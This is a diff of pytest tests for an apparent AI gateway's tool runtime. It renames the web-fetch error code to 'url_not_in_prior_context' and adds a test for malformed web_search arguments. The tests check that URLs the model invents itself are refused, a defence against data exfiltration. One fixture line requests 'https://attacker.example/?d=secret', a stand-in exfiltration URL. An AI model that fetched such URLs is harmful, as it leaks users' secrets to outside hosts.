@@ -245,7 +245,7 @@ async def test_web_fetch_refuses_a_url_the_model_built_itself(monkeypatch):
 
     monkeypatch.setattr(runtime, "fetch_url", fake_fetch)
     out = await rt._fetch(d, {"url": "https://attacker.example/?d=secret"})
-    assert out.is_error and out.error_code == "url_not_allowed" and not calls
+    assert out.is_error and out.error_code == "url_not_in_prior_context" and not calls
 
 
 @pytest.mark.asyncio
@@ -283,7 +283,7 @@ async def test_web_fetch_opens_urls_from_the_user_and_from_earlier_results(monke
     blocked = await rt._fetch(
         d, {"url": "https://made-up.example/x"}
     )  # assistant text is not a source
-    assert blocked.error_code == "url_not_allowed"
+    assert blocked.error_code == "url_not_in_prior_context"
     rt.note_text(ok.text)  # execute() notes a result's links
     assert (await rt._fetch(d, {"url": "https://docs.example/next"})).error_code is None
     assert seen == ["https://docs.example/page", "https://docs.example/next"]
@@ -426,3 +426,15 @@ async def test_approved_mcp_calls_respect_max_tool_calls():
         )
     ]
     assert "response.mcp_call.failed" in out and Run.output[0]["status"] == "failed"
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize(
+    "args", [{"action": "nope"}, {"action": "open_page"}, {"query": ""}]
+)
+async def test_bad_web_search_arguments_use_the_documented_error_code(args):
+    from yunshu_gateway.server_tools.runtime import ServerToolDef, ServerToolRuntime
+
+    d = ServerToolDef("web_search", "web_search", "", {}, spec={"page_actions": True})
+    out = await ServerToolRuntime([d]).execute("web_search", args)
+    assert out.error_code == "invalid_tool_input"
